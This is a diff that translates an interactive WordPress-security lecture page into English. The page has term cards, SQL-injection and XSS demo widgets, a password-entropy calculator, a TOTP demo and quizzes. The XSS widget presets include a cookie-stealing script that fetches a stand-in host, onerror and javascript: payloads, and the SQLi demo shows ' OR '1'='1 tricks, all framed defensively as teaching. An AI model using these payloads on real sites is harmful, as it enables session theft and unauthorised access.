@@ -651,16 +651,16 @@ code{color:var(--accent)}
   <p class="lead-p">Try to recall it yourself first, then click the card.</p>
   <div class="w-flip" data-title="10 key terms"><script type="application/json">
   [
-   {"t":"Zaiflik (vulnerability)","d":"A flaw in a program or a setting that an attacker can use to act without permission."},
-   {"t":"SQL injection (SQLi)","d":"An attack in which text entered by a user becomes part of an SQL query and changes the query’s logic."},
-   {"t":"XSS (Cross-Site Scripting)","d":"Planting a foreign JavaScript code on a site: it runs in other users’ browsers in the name of the site."},
-   {"t":"CSRF (Cross-Site Request Forgery)","d":"Sending a request through the browser of a signed-in user without their knowledge (for example, a hidden form)."},
-   {"t":"Nonce","d":"A time-limited special token in WordPress that protects against CSRF. It is added to forms and links."},
+   {"t":"Vulnerability","d":"A flaw in a program or setting that an attacker can use for unauthorised actions."},
+   {"t":"SQL injection (SQLi)","d":"An attack in which text entered by a user becomes part of an SQL query and changes its logic."},
+   {"t":"XSS (Cross-Site Scripting)","d":"Injecting foreign JavaScript into a site: it runs in other users' browsers under the site's name."},
+   {"t":"CSRF (Cross-Site Request Forgery)","d":"Sending a request through a signed-in user's browser without their knowledge (for example, a hidden form)."},
+   {"t":"Nonce","d":"A special time-limited token that protects WordPress from CSRF. Added to forms and links."},
    {"t":"Brute force","d":"Finding a password by trying all variants (or a dictionary of popular passwords) one after another."},
-   {"t":"SSL/TLS, HTTPS","d":"Brauzer va server orasidagi trafikni shifrlovchi protokol. HTTPS — TLS ustidagi HTTP; manzil satrida qulf belgisi."},
-   {"t":"2FA / TOTP","d":"Two-factor authentication: a password + a second proof. TOTP — a 6-digit code in an app that refreshes every 30 seconds."},
-   {"t":"WAF","d":"Web Application Firewall — a web application security wall: it stops malicious requests before they reach the site."},
-   {"t":"Hardening (qattiqlashtirish)","d":"The process of turning off unneeded features in a system and bringing its settings to a safe state."}
+   {"t":"SSL/TLS, HTTPS","d":"A protocol that encrypts traffic between browser and server. HTTPS is HTTP over TLS; a padlock appears in the address bar."},
+   {"t":"2FA / TOTP","d":"Two-factor authentication: a password plus a second proof. TOTP is a 6-digit code in an app that changes every 30 seconds."},
+   {"t":"WAF","d":"Web Application Firewall: stops malicious requests before they reach the site."},
+   {"t":"Hardening","d":"The process of switching off unneeded features in a system and bringing settings into a secure state."}
   ]
   </script></div>
 </section>
@@ -734,13 +734,13 @@ code{color:var(--accent)}
       if(m==='cat'){
         sql.innerHTML="SELECT * FROM wp_users\nWHERE user_login = '<span class=\"inj\">"+esc(l)+"</span>'\n  AND user_pass  = '<span class=\"inj\">"+esc(p)+"</span>'";
         var injP=/'\s*or\s*'?1'?\s*=\s*'?1/i.test(p)||/'\s*or\s*1\s*=\s*1/i.test(p), injL=/'\s*(--|#)/.test(l)||/'\s*or\s*'?1'?\s*=\s*'?1/i.test(l);
-        if(injP||injL){ out.className='m11s-out bad'; out.textContent='Login successful! The condition stayed TRUE for every row: the query returned'+(injP?U.length+' users and the program let in the first one — “'+U[0][1]+'” (the administrator).':'the password check turned into a comment (--) and disappeared.'); return; }
+        if(injP||injL){ out.className='m11s-out bad'; out.textContent='Login successful! The condition became always TRUE: the query returned '+(injP?U.length+' user(s) and the program logged in the first one: “'+U[0][1]+'” (administrator).':'the password check became a comment (--) and vanished.'); return; }
       } else {
         sql.textContent="$wpdb->prepare( \"SELECT * FROM wp_users WHERE user_login = %s AND user_pass = %s\", $login, $parol )\n→ … WHERE user_login = '"+l.replace(/'/g,"\\'")+"' AND user_pass = '"+p.replace(/'/g,"\\'")+"'";
       }
       var f=U.filter(function(u){ return u[0]===l&&u[2]===p; });
-      if(f.length){ out.className='m11s-out ok'; out.textContent='Kirish muvaffaqiyatli: '+f[0][1]+' (to‘g‘ri login va parol).'; }
-      else { out.className='m11s-out ok'; out.textContent='Wrong login or password.'+(m==='prep'&&/'/.test(l+p)?'Qo‘shtirnoq qochirildi (\\\') — u endi oddiy belgi, SQL buyrug‘i emas.':''); }
+      if(f.length){ out.className='m11s-out ok'; out.textContent='Login successful: '+f[0][1]+' (correct login and password).'; }
+      else { out.className='m11s-out ok'; out.textContent='Wrong login or password. '+(m==='prep'&&/'/.test(l+p)?'The quote was escaped (\\\'): it is now an ordinary character, not an SQL command.':''); }
     }
     w.querySelector('.m11s-go').addEventListener('click',run);
     w.querySelectorAll('input').forEach(function(i){ i.addEventListener('input',run); i.addEventListener('change',run); }); run();
@@ -802,14 +802,14 @@ WHERE user_login = 'admin' AND user_pass = '' OR '1'='1';
   <script>
   (function(){
     var w=document.getElementById('m11-xss'); if(!w) return;
-    var P=[['Oddiy izoh','Great article, thank you!'],['Qalin matn','A very <b>important</b> topic'],['Skript','<script>fetch("https://yomon.example/?c="+document.cookie)</'+'script>'],['Rasm + onerror','<img src=x onerror="alert(\'XSS\')">'],['Yolg‘on havola','<a href="javascript:alert(1)">Sovg‘ani olish</a>']];
+    var P=[['Plain comment','Great article, thank you!'],['Bold text','A very <b>important</b> topic'],['Skript','<script>fetch("https://yomon.example/?c="+document.cookie)</'+'script>'],['Image + onerror','<img src=x onerror="alert(\'XSS\')">'],['Fake link','<a href="javascript:alert(1)">Claim your gift</a>']];
     var inp=w.querySelector('.m11x-in'), pre=w.querySelector('.m11x-pre');
     function esc(s){ return s.replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/"/g,'&quot;').replace(/'/g,'&#039;'); }
     P.forEach(function(p){ var b=document.createElement('button'); b.type='button'; b.className='btn sm'; b.textContent=p[0]; b.addEventListener('click',function(){ inp.value=p[1]; upd(); }); pre.appendChild(b); });
     function danger(s){
       var r=[];
-      if(/<script/i.test(s)) r.push('The &lt;script&gt; block runs — cookies or page data are sent to a foreign server');
-      if(/\son[a-z]+\s*=/i.test(s)) r.push('hodisa atributi ('+(s.match(/\s(on[a-z]+)\s*=/i)||['',''])[1]+') runs code');
+      if(/<script/i.test(s)) r.push('the &lt;script&gt; block runs: cookies or page data are sent to a foreign server');
+      if(/\son[a-z]+\s*=/i.test(s)) r.push('event attribute ('+(s.match(/\s(on[a-z]+)\s*=/i)||['',''])[1]+') runs the code');
       if(/javascript:/i.test(s)) r.push('the code runs when the javascript: link is clicked');
       if(/<iframe|<object|<embed/i.test(s)) r.push('a foreign page/object is embedded');
       return r;
@@ -817,10 +817,10 @@ WHERE user_login = 'admin' AND user_pass = '' OR '1'='1';
     function upd(){
       var s=inp.value, d=danger(s), r1=w.querySelector('.m11x-r1'), r2=w.querySelector('.m11x-r2');
       var vis=s.replace(/<script[\s\S]*?<\/script>/gi,'').replace(/<(?!\/?(b|i|strong|em)>)[^>]*>/gi,'');
-      r1.innerHTML='<div class="m11x-v"></div>'+(d.length?'<div class="m11x-alarm">✕ Brauzer: '+d.join('; ')+'</div>':'<div class="m11x-safe">No dangerous code found</div>')+'<div class="m11x-src"></div>';
-      r1.querySelector('.m11x-v').innerHTML=vis.replace(/<(?!\/?(b|i|strong|em)>)/gi,'&lt;') || '<i style="color:var(--muted)">(ko‘rinmaydigan element)</i>';
+      r1.innerHTML='<div class="m11x-v"></div>'+(d.length?'<div class="m11x-alarm">✕ Browser: '+d.join('; ')+'</div>':'<div class="m11x-safe">No dangerous code found</div>')+'<div class="m11x-src"></div>';
+      r1.querySelector('.m11x-v').innerHTML=vis.replace(/<(?!\/?(b|i|strong|em)>)/gi,'&lt;') || '<i style="color:var(--muted)">(invisible element)</i>';
       r1.querySelector('.m11x-src').textContent='HTML: '+s;
-      r2.innerHTML='<div class="m11x-v2"></div><div class="m11x-safe">✓ The tags became text — nothing is executed</div><div class="m11x-src"></div>';
+      r2.innerHTML='<div class="m11x-v2"></div><div class="m11x-safe">✓ The tags became text: nothing is executed</div><div class="m11x-src"></div>';
       r2.querySelector('.m11x-v2').textContent=s;
       r2.querySelector('.m11x-src').textContent='HTML: '+esc(s);
     }
@@ -847,7 +847,7 @@ WHERE user_login = 'admin' AND user_pass = '' OR '1'='1';
 }
 <span class="tn">$id</span> = <span class="tb">absint</span>( <span class="tn">$_POST</span>[<span class="ts">'bron_id'</span>] );                  <span class="tc">// 3) tozalash</span></pre>
   <div class="w-order" data-title="The correct order in a form handler" data-desc="In what order should the code that receives a “save” request from the admin panel perform its checks?"><script type="application/json">
-  ["Nonce’ni tekshirish: <code>wp_verify_nonce()</code> / <code>check_admin_referer()</code>","Huquqni tekshirish: <code>current_user_can()</code>","Kirish ma’lumotlarini tozalash: <code>sanitize_text_field()</code>, <code>absint()</code>","Bazaga yozish: <code>$wpdb-&gt;prepare()</code> yoki <code>update_option()</code>","Chiqishda qochirish: <code>esc_html()</code>"]
+  ["Check the nonce: <code>wp_verify_nonce()</code> / <code>check_admin_referer()</code>","Check permission: <code>current_user_can()</code>","Sanitise input: <code>sanitize_text_field()</code>, <code>absint()</code>","Write to the database: <code>$wpdb-&gt;prepare()</code> or <code>update_option()</code>","Escape on output: <code>esc_html()</code>"]
   </script></div>
 
   <h3>4. Brute force: guessing the password</h3>
@@ -889,12 +889,12 @@ WHERE user_login = 'admin' AND user_pass = '' OR '1'='1';
     function fmt(s){
       if(!isFinite(s)) return 'cheksiz';
       var y=s/31557600;
-      if(s<60) return Math.max(1,Math.round(s))+' soniya';
-      if(s<3600) return Math.round(s/60)+' daqiqa';
-      if(s<86400) return Math.round(s/3600)+' soat';
+      if(s<60) return Math.max(1,Math.round(s))+' s';
+      if(s<3600) return Math.round(s/60)+' min';
+      if(s<86400) return Math.round(s/3600)+' h';
       if(y<1) return Math.round(s/86400)+' kun';
       if(y<1e3) return Math.round(y)+' yil';
-      if(y<1e6) return Math.round(y/1e3)+' ming yil';
+      if(y<1e6) return Math.round(y/1e3)+' thousand years';
       if(y<1e9) return Math.round(y/1e6)+' million yil';
       return y.toExponential(1).replace('e+',' × 10^')+' yil';
     }
@@ -906,10 +906,10 @@ WHERE user_login = 'admin' AND user_pass = '' OR '1'='1';
       var big=w.querySelector('.m11b-big'), bar=w.querySelector('.m11b-bar i'), note=w.querySelector('.m11b-note');
       if(!n){ big.textContent='Choose the character types'; bar.style.width='0'; note.textContent=''; return; }
       var bits=L*Math.log2(n), comb=Math.pow(n,L), t=comb/2/rate;
-      big.textContent=tfa?'Even if the password is found — no access':'≈ '+fmt(t);
+      big.textContent=tfa?'Even if the password is found, no access':'≈ '+fmt(t);
       var lvl=Math.min(100,bits/1.0);
       bar.style.width=(tfa?100:lvl)+'%'; bar.style.background=tfa||bits>=60?'var(--ok)':bits>=40?'var(--warn)':'var(--bad)';
-      note.innerHTML='Kombinatsiyalar: '+n+'<sup>'+L+'</sup> ≈ '+comb.toExponential(2).replace('e+',' × 10^')+' · entropiya ≈ '+Math.round(bits)+' bits. On average the attacker has to try half of the combinations.'+(tfa?' 2FA: the attacker does not have the 30-second code on your phone.':'')+' <i>A password from a dictionary (for example, admin123) is found in a few seconds — the formula applies only to random passwords.</i>';
+      note.innerHTML='Combinations: '+n+'<sup>'+L+'</sup> ≈ '+comb.toExponential(2).replace('e+',' × 10^')+' · entropy ≈ '+Math.round(bits)+' bits. On average the attacker has to try half of the combinations.'+(tfa?' 2FA: the attacker does not have the 30-second code from your phone.':'')+' <i>A dictionary password (for example, admin123) is found in seconds; the formula applies only to random passwords.</i>';
     }
     w.querySelectorAll('input').forEach(function(i){ i.addEventListener('input',upd); i.addEventListener('change',upd); }); upd();
   })();
@@ -925,7 +925,7 @@ p = input()
 # 2) bit = int(len(p) * math.log2(alifbo))
 # 3) baho va natijani chiqaring
   </script>
-  <script type="application/json" class="testlar">[{"in":"T0g#ri-Kalit!","out":"13 belgi, alifbo 95, 85 bit: kuchli"},{"in":"olma-uzum-anor-behi","out":"19 belgi, alifbo 59, 111 bit: kuchli","nom":"parol-ibora"},{"in":"Salom12","out":"7 belgi, alifbo 62, 41 bit: o‘rtacha"},{"in":"xyzw","out":"4 belgi, alifbo 26, 18 bit: kuchsiz"},{"in":"Andijon2026","out":"11 belgi, alifbo 62, 65 bit: kuchsiz (mashhur so‘z bor)","nom":"bit ko‘p, lekin lug‘atda"},{"in":"12345678","out":"8 belgi, alifbo 10, 26 bit: kuchsiz (mashhur so‘z bor)"}]</script>
+  <script type="application/json" class="testlar">[{"in":"T0g#ri-Kalit!","out":"13 belgi, alifbo 95, 85 bit: kuchli"},{"in":"olma-uzum-anor-behi","out":"19 belgi, alifbo 59, 111 bit: kuchli","nom":"passphrase"},{"in":"Salom12","out":"7 belgi, alifbo 62, 41 bit: o‘rtacha"},{"in":"xyzw","out":"4 belgi, alifbo 26, 18 bit: kuchsiz"},{"in":"Andijon2026","out":"11 belgi, alifbo 62, 65 bit: kuchsiz (mashhur so‘z bor)","nom":"many bits, but in a dictionary"},{"in":"12345678","out":"8 belgi, alifbo 10, 26 bit: kuchsiz (mashhur so‘z bor)"}]</script>
   <script type="text/plain" class="yechim">
 import math
 MASHHUR = ["parol", "password", "qwerty", "12345", "admin", "andijon"]
@@ -949,7 +949,7 @@ print(f"{len(p)} belgi, alifbo {alifbo}, {bit} bit: {baho}")
   </script></div>
 
   <div class="w-match" data-title="Each attack and the main defence against it"><script type="application/json">
-  [["SQL injection","<code>$wpdb-&gt;prepare()</code>, <code>absint()</code>"],["Stored XSS (in a comment)","<code>esc_html()</code>, <code>wp_kses_post()</code>"],["CSRF","nonce: <code>wp_nonce_field()</code> + <code>wp_verify_nonce()</code>"],["Brute force","limiting attempts, a strong password, 2FA"],["An unauthorized action (privilege escalation)","<code>current_user_can()</code>"],["Eavesdropping on traffic (on Wi-Fi)","SSL/TLS — HTTPS"]]
+  [["SQL injection","<code>$wpdb-&gt;prepare()</code>, <code>absint()</code>"],["Stored XSS (in a comment)","<code>esc_html()</code>, <code>wp_kses_post()</code>"],["CSRF","nonce: <code>wp_nonce_field()</code> + <code>wp_verify_nonce()</code>"],["Brute force","limiting attempts, a strong password, 2FA"],["Unauthorised action (privilege escalation)","<code>current_user_can()</code>"],["Traffic sniffing (on Wi-Fi)","SSL/TLS: HTTPS"]]
   </script></div>
 </section>
 
@@ -1033,17 +1033,17 @@ RewriteRule ^(.*)$ https://%{HTTP_HOST}/$1 [R=301,L]
     function tick(){
       var now=Date.now()/1000, step=Math.floor(now/30), left=30-Math.floor(now%30);
       w.querySelector('.m11t-ring i').style.width=(left/30*100)+'%';
-      w.querySelector('.m11t-left').textContent=left+' seconds until the new code';
+      w.querySelector('.m11t-left').textContent=left+' s until a new code';
       if(!ok||!keyP){ w.querySelector('.m11t-code').textContent='— — —'; w.querySelector('.m11t-left').textContent='Your browser does not support Web Crypto (https or localhost is required)'; return; }
       totp(step).then(function(c){ w.querySelector('.m11t-code').textContent=c.slice(0,3)+' '+c.slice(3); }).catch(function(){});
     }
     w.querySelector('.m11t-go').addEventListener('click',function(){
       var v=w.querySelector('.m11t-in').value.replace(/\D/g,''), r=w.querySelector('.m11t-res');
-      if(!ok||!keyP){ r.textContent='Could not calculate the TOTP.'; return; }
+      if(!ok||!keyP){ r.textContent='Could not compute the TOTP.'; return; }
       var st=Math.floor(Date.now()/1000/30);
       Promise.all([totp(st-1),totp(st),totp(st+1)]).then(function(cs){
-        if(cs.indexOf(v)>-1){ r.style.color='var(--ok)'; r.textContent='✓ Kod to‘g‘ri — xush kelibsiz! (audit: 2FA_OK user=malika)'; }
-        else { r.style.color='var(--bad)'; r.textContent='✕ The code is wrong or expired. Even if the password is correct, sign-in was denied.'; }
+        if(cs.indexOf(v)>-1){ r.style.color='var(--ok)'; r.textContent='✓ The code is correct: welcome! (audit: 2FA_OK user=malika)'; }
+        else { r.style.color='var(--bad)'; r.textContent='✕ The code is wrong or expired. Access is refused even if the password is correct.'; }
       });
     });
     tick(); setInterval(tick,1000);
@@ -1072,10 +1072,10 @@ RewriteRule ^(.*)$ https://%{HTTP_HOST}/$1 [R=301,L]
   </tbody></table></div>
 
   <div class="w-tf" data-title="Quick check: topic 11.2"><script type="application/json">
-  [{"s":"HTTPS protects a site from all attacks.","a":false,"e":"HTTPS faqat yo‘ldagi trafikni shifrlaydi; SQLi, XSS, kuchsiz parolga qarshi boshqa choralar kerak."},
-   {"s":"For the phone to calculate a TOTP code, it must be connected to the internet.","a":false,"e":"Kod maxfiy kalit va joriy vaqtdan lokal hisoblanadi; faqat soat to‘g‘ri bo‘lishi kerak."},
-   {"s":"<code>DISALLOW_FILE_EDIT</code> turns off the theme and plugin editor in the admin panel.","a":true,"e":"The ability to write PHP code through a compromised admin account disappears."},
-   {"s":"Changing the login URL is the only sufficient protection against brute force.","a":false,"e":"Bu faqat «shovqin»ni kamaytiradi; asosiy himoya — kuchli parol, urinishlarni cheklash va 2FA."}]
+  [{"s":"HTTPS protects a site from all attacks.","a":false,"e":"HTTPS only encrypts traffic in transit; other measures are needed against SQLi, XSS and weak passwords."},
+   {"s":"The phone must be connected to the Internet to calculate a TOTP code.","a":false,"e":"The code is calculated locally from the secret key and the current time; only the clock must be correct."},
+   {"s":"<code>DISALLOW_FILE_EDIT</code> disables the theme and plugin editor in the admin panel.","a":true,"e":"The ability to write PHP code through a compromised admin account disappears."},
+   {"s":"Changing the login address is sufficient protection against brute force on its own.","a":false,"e":"It only reduces the “noise”; the real protection is a strong password, limiting attempts and 2FA."}]
   </script></div>
 </section>
 
@@ -1117,7 +1117,7 @@ RewriteRule ^(.*)$ https://%{HTTP_HOST}/$1 [R=301,L]
   <script>
   (function(){
     var w=document.getElementById('m11-plug'); if(!w) return;
-    var N=[['waf','Firewall (WAF)'],['scan','Malware scanner'],['limit','Limiting login attempts'],['tfa','2FA'],['log','Faoliyat jurnali'],['ssl','HTTPS / mixed content'],['hard','Qattiqlashtirish']];
+    var N=[['waf','Firewall (WAF)'],['scan','Malware scanner'],['limit','Limiting login attempts'],['tfa','2FA'],['log','Activity log'],['ssl','HTTPS / mixed content'],['hard','Qattiqlashtirish']];
     var P=[['Wordfence Security',['waf','scan','limit','tfa'],1],['Sucuri Security',['scan','log','hard'],0],['Solid Security',['limit','tfa','hard','log'],1],['Limit Login Attempts Reloaded',['limit'],0],['WP 2FA',['tfa'],0],['Really Simple Security',['ssl','hard'],0],['WP Activity Log',['log'],0]];
     var on=[false,false,false,false,false,false,false];
     var list=w.querySelector('.m11p-list');
@@ -1128,10 +1128,10 @@ RewriteRule ^(.*)$ https://%{HTTP_HOST}/$1 [R=301,L]
       var nd=w.querySelector('.m11p-need'); nd.innerHTML='';
       var full=0; N.forEach(function(n){ var s=document.createElement('span'); s.className=cov[n[0]]?'y':'n'; s.textContent=(cov[n[0]]?'✓ ':'✕ ')+n[1]+(cov[n[0]]>1?' ×'+cov[n[0]]:''); nd.appendChild(s); if(cov[n[0]]) full++; });
       var m=[];
-      if(big>1) m.push('<b style="color:var(--bad)">Conflict:</b> two “all-in-one” plugins (Wordfence + Solid Security) — the firewall and login rules run twice, the site slows down or you get locked out yourself.');
-      if(cov.tfa>1||cov.limit>1) m.push('The same job is turned on in several plugins — turn it off in one of them.');
-      if(full===N.length&&big<=1&&!(cov.tfa>1||cov.limit>1)) m.push('<b style="color:var(--ok)">Excellent:</b> all needs'+cnt+' are covered with plugin(s), with no serious conflict (if the scanner or hardening is in two places, one of them can be turned off).');
-      else if(!m.length) m.push('Yopilmagan ehtiyojlar: '+(N.length-full)+' ta. Har bir yangi plagin — qo‘shimcha kod va yangilanish talab qiladi; minimal to‘plamga intiling.');
+      if(big>1) m.push('<b style="color:var(--bad)">Conflict:</b> two “all-in-one” plugins (Wordfence + Solid Security): firewall and login rules run twice, so the site slows down or you get locked out yourself.');
+      if(cov.tfa>1||cov.limit>1) m.push('The same task is enabled in several plugins; turn it off in one of them.');
+      if(full===N.length&&big<=1&&!(cov.tfa>1||cov.limit>1)) m.push('<b style="color:var(--ok)">Excellent:</b> all needs are covered. Plugins used: '+cnt+' , with no serious conflicts (if scanning or hardening is enabled in two places, you can turn one off).');
+      else if(!m.length) m.push('Uncovered needs: '+(N.length-full)+' in total. Every new plugin means extra code and more updates; aim for a minimal set.');
       w.querySelector('.m11p-msg').innerHTML=m.join('<br>');
     }
     upd();
@@ -1174,27 +1174,27 @@ RewriteRule ^(.*)$ https://%{HTTP_HOST}/$1 [R=301,L]
     <li>Layered defence: updates, least privilege, <code>DISALLOW_FILE_EDIT</code>, backups, one main security plugin.</li>
   </ol></div>
   <div class="w-tf" data-title="True or false?"><script type="application/json">
-  [{"s":"<code>sanitize_text_field()</code> chiqishdagi XSS’dan to‘liq himoya qiladi, shuning uchun <code>esc_html()</code> kerak emas.","a":false,"e":"Tozalash va qochirish — ikki xil bosqich; chiqishda kontekstga mos esc_* baribir kerak."},
-   {"s":"A nonce protects against CSRF, but it does not check the user’s capability.","a":true,"e":"Shu sababli current_user_can() alohida tekshiriladi."},
-   {"s":"Finding a random 12-character password by brute force is twice as hard as a 6-character one.","a":false,"e":"Qiyinlik eksponensial o‘sadi: alifbo^12 / alifbo^6 = alifbo^6 baravar."},
-   {"s":"It is recommended to fully enable Wordfence and Solid Security at the same time.","a":false,"e":"The functions overlap and conflicts appear."},
-   {"s":"Let’s Encrypt issues free SSL certificates.","a":true,"e":"Many hosting providers install and renew it automatically."}]
+  [{"s":"<code>sanitize_text_field()</code> fully protects against XSS on output, so <code>esc_html()</code> is not needed.","a":false,"e":"Sanitizing and escaping are two different stages; on output you still need the esc_* function that fits the context."},
+   {"s":"A nonce protects against CSRF but does not check the user’s permissions.","a":true,"e":"That is why current_user_can() is checked separately."},
+   {"s":"Brute-forcing a random 12-character password is twice as hard as a 6-character one.","a":false,"e":"The difficulty grows exponentially: alphabet^12 / alphabet^6 = alphabet^6 times."},
+   {"s":"It is recommended to enable Wordfence and Solid Security fully at the same time.","a":false,"e":"Their features overlap and cause conflicts."},
+   {"s":"Let’s Encrypt issues free SSL certificates.","a":true,"e":"Many hosting providers install and renew them automatically."}]
   </script></div>
 </section>
 
 <section class="sec" data-toc="Final test" data-sub="Assessment">
   <h2>Final test</h2>
   <div class="w-quiz" data-title="Final test for Lecture 11"><script type="application/json">
-  [{"q":"<code>' OR '1'='1</code> qatori qaysi hujumga xos?","o":["SQL injection","XSS","CSRF","DDoS"],"a":0,"e":"It makes the query’s condition always TRUE."},
-   {"q":"What is the main defense against SQL injection in WordPress?","o":["<code>$wpdb-&gt;prepare()</code>","<code>esc_html()</code>","<code>wp_nonce_field()</code>","<code>FORCE_SSL_ADMIN</code>"],"a":0,"e":"Values are put in through placeholders, with escaping."},
-   {"q":"The <code>&lt;script&gt;</code> in a comment ran in other users’ browsers. This is…","o":["stored XSS","reflected XSS","SQL injection","brute force"],"a":0,"e":"The code is stored in the database and runs on every view."},
-   {"q":"Which is the correct function for outputting a user’s link in the <code>href</code> attribute?","o":["<code>esc_url()</code>","<code>esc_html()</code>","<code>absint()</code>","<code>sanitize_title()</code>"],"a":0,"e":"esc_url removes dangerous schemes such as javascript:."},
-   {"q":"What protects against a CSRF attack in WordPress?","o":["Nonce","Kuchli parol","Jadval prefiksi","CDN"],"a":0,"e":"A token inside the form proves that the request really came from the site."},
-   {"q":"How often does a TOTP code usually refresh?","o":["30 soniyada","24 soatda","It is sent to the email on every sign-in","5 daqiqada"],"a":0,"e":"The usual step under RFC 6238 is 30 seconds."},
-   {"q":"With which code is a permanent redirect from HTTP to HTTPS made?","o":["301","302","404","500"],"a":0,"e":"301 — Moved Permanently; qidiruv tizimlari ham yangi manzilni eslab qoladi."},
-   {"q":"Which constant turns off the theme/plugin file editor in the admin panel?","o":["<code>DISALLOW_FILE_EDIT</code>","<code>WP_DEBUG</code>","<code>FORCE_SSL_ADMIN</code>","<code>WP_CACHE</code>"],"a":0,"e":"wp-config.php ga true bilan yoziladi."},
-   {"q":"A lightweight plugin that only limits login attempts?","o":["Limit Login Attempts Reloaded","WooCommerce","Yoast SEO","Duplicator"],"a":0,"e":"A single-purpose plugin."},
-   {"q":"A password was lengthened from 8 to 10 characters (alphabet 62). How does the number of combinations change?","o":["62² = 3844 baravar ortadi","2 baravar ortadi","10 baravar ortadi","o‘zgarmaydi"],"a":0,"e":"62¹⁰ / 62⁸ = 62²."}]
+  [{"q":"Which attack is the string <code>' OR '1'='1</code> typical of?","o":["SQL injection","XSS","CSRF","DDoS"],"a":0,"e":"It makes the query condition always TRUE."},
+   {"q":"What is the main protection against SQL injection in WordPress?","o":["<code>$wpdb-&gt;prepare()</code>","<code>esc_html()</code>","<code>wp_nonce_field()</code>","<code>FORCE_SSL_ADMIN</code>"],"a":0,"e":"Values are inserted through placeholders and escaped."},
+   {"q":"A <code>&lt;script&gt;</code> in a comment ran in other users’ browsers. This is…","o":["stored XSS","reflected XSS","SQL injection","brute force"],"a":0,"e":"The code is saved in the database and runs on every view."},
+   {"q":"Which function is right for outputting a user’s link in an <code>href</code> attribute?","o":["<code>esc_url()</code>","<code>esc_html()</code>","<code>absint()</code>","<code>sanitize_title()</code>"],"a":0,"e":"esc_url removes dangerous schemes such as javascript:."},
+   {"q":"What protects against a CSRF attack in WordPress?","o":["Nonce","Strong password","Table prefix","CDN"],"a":0,"e":"A token in the form proves that the request really came from the site."},
+   {"q":"How often does a TOTP code usually change?","o":["In 30 seconds","In 24 hours","It is emailed at every sign-in","In 5 minutes"],"a":0,"e":"Under RFC 6238 the typical time step is 30 seconds."},
+   {"q":"Which status code is used for a permanent redirect from HTTP to HTTPS?","o":["301","302","404","500"],"a":0,"e":"301 means Moved Permanently; search engines also remember the new address."},
+   {"q":"Which constant disables the theme/plugin file editor in the admin panel?","o":["<code>DISALLOW_FILE_EDIT</code>","<code>WP_DEBUG</code>","<code>FORCE_SSL_ADMIN</code>","<code>WP_CACHE</code>"],"a":0,"e":"It is added to wp-config.php with the value true."},
+   {"q":"Which lightweight plugin only limits login attempts?","o":["Limit Login Attempts Reloaded","WooCommerce","Yoast SEO","Duplicator"],"a":0,"e":"A single-purpose plugin."},
+   {"q":"A password was lengthened from 8 to 10 characters (alphabet of 62). How does the number of combinations change?","o":["It grows 62² = 3844 times","It doubles","It grows 10 times","It does not change"],"a":0,"e":"62¹⁰ / 62⁸ = 62²."}]
   </script></div>
 </section>
 
@@ -1223,18 +1223,18 @@ RewriteRule ^(.*)$ https://%{HTTP_HOST}/$1 [R=301,L]
     <li>Justify a set of security plugins for the site type in your variant (2–3 plugins, and why exactly these).</li>
   </ol>
   <div class="w-variant" data-title="Individual assignment"><script type="application/json">
-  ["Qidiruv natijasi sahifasi: <code>echo $_GET['s']</code> — reflected XSS va uning tuzatilishi; sayt: yangiliklar portali.",
-   "Kitob qidiruvi: <code>$wpdb-&gt;get_results(\"… LIKE '%$q%'\")</code> — SQLi va <code>$wpdb-&gt;esc_like()</code> + prepare bilan tuzatish; sayt: kutubxona.",
-   "Izohlar formasi: stored XSS (esc_html va wp_kses_post farqi); sayt: blog.",
-   "Admin sozlamalar formasi nonce’siz — CSRF va tuzatish; sayt: restoran.",
-   "Bron o‘chirish havolasi (<code>?delete=ID</code>) — nonce va current_user_can bilan himoyalash; sayt: mehmonxona.",
-   "Profil maydoni (veb-sayt manzili) — <code>esc_url()</code> va javascript: sxemasi; sayt: talabalar portali.",
-   "Login sahifasi: brute force tahlili — Limit Login + 2FA sozlash va hisob-kitob (parol entropiyasi); sayt: universitet.",
-   "AJAX ishlov beruvchi (<code>wp_ajax_</code>) — nonce va huquq tekshiruvi; sayt: onlayn do‘kon savati.",
-   "Fayl yuklash formasi — fayl turini tekshirish (<code>wp_check_filetype</code>) va uploads’da PHP’ni taqiqlash; sayt: rezyume portali.",
-   "Shortcode atributi chiqishi — <code>esc_attr()</code> va reflected XSS; sayt: sayohat agentligi.",
-   "Maxsus jadvaldan hisobot — ID bo‘yicha SQLi, <code>absint</code> + prepare; sayt: klinika navbatlari.",
-   "HTTP’dan HTTPS’ga ko‘chirish rejasi: aralash kontent, 301, FORCE_SSL_ADMIN, HSTS; sayt: hokimlik axborot portali."]
+  ["Search results page: <code>echo $_GET['s']</code>, a reflected XSS and its fix; site: a news portal.",
+   "Book search: <code>$wpdb-&gt;get_results(\"… LIKE '%$q%'\")</code> is SQLi; fix it with <code>$wpdb-&gt;esc_like()</code> + prepare; site: a library.",
+   "Comment form: stored XSS (the difference between esc_html and wp_kses_post); site: a blog.",
+   "An admin settings form without a nonce: CSRF and the fix; site: a restaurant.",
+   "Booking delete link (<code>?delete=ID</code>): protect it with a nonce and current_user_can; site: a hotel.",
+   "Profile field (website address): <code>esc_url()</code> and the javascript: scheme; site: a student portal.",
+   "Login page: brute-force analysis, setting up Limit Login + 2FA and a calculation (password entropy); site: a university.",
+   "AJAX handler (<code>wp_ajax_</code>): nonce and permission check; site: an online shop cart.",
+   "File upload form: check the file type (<code>wp_check_filetype</code>) and block PHP in uploads; site: a résumé portal.",
+   "Shortcode attribute output: <code>esc_attr()</code> and reflected XSS; site: a travel agency.",
+   "Report from a custom table: SQLi through an ID, <code>absint</code> + prepare; site: clinic queues.",
+   "Plan for moving from HTTP to HTTPS: mixed content, 301, FORCE_SSL_ADMIN, HSTS; site: a city administration information portal."]
   </script></div>
   <div class="table-wrap"><div class="cap">Assessment criteria (individual assignment)</div>
   <table><thead><tr><th>Criterion</th><th>Points</th></tr></thead><tbody>
@@ -1455,7 +1455,7 @@ $$('.w-flip').forEach(function(w){
   var data=readJSON(w); if(!data) return; shell(w,'Key terms','Click a card to see its definition');
   var g=el('div','flip-grid'); w.appendChild(g); var opened=0;
   data.forEach(function(d){ var f=el('div','flip','<div class="fi"><div class="ff"><b>'+d.t+'</b><small>click — definition</small></div><div class="fbk">'+d.d+'</div></div>'); f.tabIndex=0; f.setAttribute('role','button');
-    function tog(){ f.classList.toggle('on'); if(!f.dataset.o){f.dataset.o=1;opened++; $('.w-score',w).textContent=opened+' / '+data.length+' ochildi';} }
